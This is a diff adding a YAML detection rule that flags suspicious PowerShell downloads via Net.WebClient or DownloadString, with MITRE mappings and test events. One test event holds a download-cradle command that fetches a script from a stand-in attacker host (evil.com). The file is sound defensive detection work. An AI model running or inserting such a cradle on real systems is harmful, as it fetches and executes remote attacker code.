@@ -1,0 +1,38 @@
+id: SX-EXEC-002
+title: Suspicious PowerShell Download
+status: stable
+severity: high
+author: SentinelX
+description: Detects PowerShell downloading remote content via System.Net.WebClient or Invoke-WebRequest
+logsource:
+  category: process_creation
+detection:
+  selection:
+    event_type: PROCESS_CREATION
+    process_command_line|contains:
+      - Net.WebClient
+      - DownloadString
+  condition: selection
+mitre:
+  tactic: TA0002
+  technique: T1059.001
+tags:
+  - powershell
+  - download
+  - c2
+risk_score: 75
+false_positives:
+  - Legitimate script updates
+  - Package management
+tests:
+  - name: PowerShell download cradle
+    event:
+      event_type: PROCESS_CREATION
+      process_command_line: powershell -Command (New-Object Net.WebClient).DownloadString('http://evil.com/payload.ps1')
+      hostname: SRV-EXEC
+    expected: MATCH
+  - name: Normal PowerShell
+    event:
+      event_type: PROCESS_CREATION
+      process_command_line: powershell Get-Service
+    expected: NO_MATCH
